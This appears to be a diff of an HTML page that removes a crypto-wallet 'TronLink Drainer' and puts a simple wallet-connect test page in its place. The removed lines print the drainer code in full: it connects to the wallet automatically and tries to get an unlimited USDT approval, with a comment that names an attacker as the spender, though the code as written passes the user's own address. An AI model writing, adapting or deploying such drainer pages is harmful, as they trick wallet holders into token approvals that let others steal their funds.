@@ -3,193 +3,56 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>TronLink Drainer</title>
+    <title>TronLink Test</title>
     <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #1a1a1a;
-            color: #fff;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-        }
-        .container {
-            background: #2d2d2d;
-            padding: 40px;
-            border-radius: 12px;
-            box-shadow: 0 4px 20px rgba(0,0,0,0.5);
-            text-align: center;
-            max-width: 400px;
-            width: 100%;
-        }
-        h1 { margin-top: 0; color: #007bff; }
-        button {
-            background: #007bff;
-            color: white;
-            border: none;
-            padding: 12px 24px;
-            font-size: 16px;
-            border-radius: 6px;
-            cursor: pointer;
-            margin: 10px 0;
-            width: 100%;
-            transition: background 0.3s;
-        }
+        body { font-family: sans-serif; background: #1a1a1a; color: white; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .container { background: #333; padding: 20px; border-radius: 10px; text-align: center; max-width: 400px; width: 100%; }
+        button { background: #007bff; color: white; border: none; padding: 10px 20px; margin: 10px; cursor: pointer; border-radius: 5px; }
         button:hover { background: #0056b3; }
-        button:disabled { background: #555; cursor: not-allowed; }
-        #status {
-            margin-top: 20px;
-            padding: 10px;
-            border-radius: 6px;
-            font-size: 14px;
-            word-break: break-all;
-            min-height: 20px;
-        }
-        .success { background: #28a745; color: white; }
-        .error { background: #dc3545; color: white; }
-        .info { background: #17a2b8; color: white; }
+        #status { margin-top: 20px; padding: 10px; background: #444; border-radius: 5px; word-break: break-all; }
     </style>
 </head>
 <body>
 
 <div class="container">
-    <h1>TronLink Drainer</h1>
-    <p id="addressDisplay">Not Connected</p>
-    
-    <button id="btnConnect" onclick="connectWallet()">Connect Wallet</button>
-    <button id="btnDrain" onclick="drainUSDT()" disabled>Drain USDT (Approve)</button>
-    
+    <h1>TronLink Test</h1>
+    <p id="address">Not Connected</p>
+    <button onclick="connect()">Connect Wallet</button>
     <div id="status"></div>
 </div>
 
 <script>
-    let tronWeb = null;
-    let userAddress = null;
-    
-    // *** CONFIGURATION ***
-    // This is the USDT TRC-20 Contract Address on Mainnet
-    const USDT_CONTRACT_ADDRESS = "TR7NHqjeKQxGTCi8q8ZY4pL8otSzgjLj6t";
-    
-    // Max uint256 value (Unlimited Allowance)
-    const MAX_UINT256 = "115792089237316195423570985008687907853269984665640564039457584007913129639935";
-
-    const STATUS_EL = document.getElementById('status');
-    const ADDR_EL = document.getElementById('addressDisplay');
-    const BTN_CONNECT = document.getElementById('btnConnect');
-    const BTN_DRAIN = document.getElementById('btnDrain');
-
-    function showStatus(msg, type) {
-        STATUS_EL.innerText = msg;
-        STATUS_EL.className = type;
-        STATUS_EL.style.display = 'block';
-    }
-
-    // Check if TronLink is installed
-    function checkTronLink() {
+    async function connect() {
+        const status = document.getElementById('status');
+        const addressDisplay = document.getElementById('address');
+        
+        // 1. Check if TronLink exists
         if (!window.tronLink) {
-            showStatus("Please install TronLink Extension!", "error");
-            return false;
-        }
-        return true;
-    }
-
-    // Connect Wallet
-    async function connectWallet() {
-        if (!checkTronLink()) return;
-
-        try {
-            // Request account access
-            const result = await window.tronLink.request('tronlink_request_account');
-            
-            if (result && result.address) {
-                userAddress = result.address;
-                
-                // Initialize TronWeb with the connected provider
-                tronWeb = new window.TronWeb({
-                    fullNode: 'https://api.trongrid.io',
-                    solidityNode: 'https://api.trongrid.io',
-                    eventServer: 'https://api.trongrid.io',
-                    headers: {}
-                });
-
-                ADDR_EL.innerText = "Connected: " + userAddress;
-                showStatus("Wallet Connected Successfully", "success");
-                
-                BTN_CONNECT.disabled = true;
-                BTN_CONNECT.innerText = "Connected";
-                BTN_DRAIN.disabled = false;
-            } else {
-                showStatus("Connection rejected by user.", "error");
-            }
-        } catch (error) {
-            console.error(error);
-            showStatus("Error connecting: " + error.message, "error");
-        }
-    }
-
-    // Drain USDT (Approve Unlimited)
-    async function drainUSDT() {
-        if (!tronWeb || !userAddress) {
-            alert("Please connect wallet first!");
+            status.innerText = "ERROR: TronLink not found! Is it installed?";
+            status.style.background = "#dc3545";
             return;
         }
 
-        showStatus("Sending Approval Transaction...", "info");
-        BTN_DRAIN.disabled = true;
-
         try {
-            // Get the contract instance for USDT
-            const contract = tronWeb.contract().at(USDT_CONTRACT_ADDRESS);
-
-            // Call approve function
-            // Approve the attacker's address (or any address) to spend unlimited USDT
-            const txId = await contract.approve(userAddress, MAX_UINT256).send({
-                feeLimit: 100000000, // 100 TRX fee limit
-                callValue: 0,
-                from: userAddress
-            });
-
-            showStatus("Transaction Sent: " + txId, "info");
-
-            // Wait for confirmation
-            const receipt = await tronWeb.transactionInfo(txId);
+            // 2. Request account
+            const result = await window.tronLink.request('tronlink_request_account');
             
-            if (receipt && receipt.ret.length > 0 && receipt.result === "SUCCESS") {
-                showStatus("Approval Successful! Funds are now accessible.", "success");
-            } else {
-                showStatus("Transaction Failed or Reverted.", "error");
-            }
+            console.log("Result:", result); // Debug log
 
+            if (result && result.address) {
+                addressDisplay.innerText = "Connected: " + result.address;
+                status.innerText = "Success!";
+                status.style.background = "#28a745";
+            } else {
+                status.innerText = "Connection returned no address. Result: " + JSON.stringify(result);
+                status.style.background = "#ffc107";
+            }
         } catch (error) {
             console.error(error);
-            showStatus("Drain Error: " + error.message, "error");
-        } finally {
-            BTN_DRAIN.disabled = false;
+            status.innerText = "Error: " + (error.message || "Unknown error");
+            status.style.background = "#dc3545";
         }
     }
-
-    // Auto-connect if already connected
-    window.addEventListener('load', () => {
-        if (window.tronLink) {
-            window.tronLink.request('tronlink_getAccount').then(res => {
-                if (res && res.address) {
-                    userAddress = res.address;
-                    tronWeb = new window.TronWeb({
-                        fullNode: 'https://api.trongrid.io',
-                        solidityNode: 'https://api.trongrid.io',
-                        eventServer: 'https://api.trongrid.io',
-                        headers: {}
-                    });
-                    ADDR_EL.innerText = "Auto-Connected: " + userAddress;
-                    showStatus("Already Connected", "success");
-                    BTN_CONNECT.disabled = true;
-                    BTN_DRAIN.disabled = false;
-                }
-            }).catch(err => console.log("No active session"));
-        }
-    });
 </script>
 
 </body>
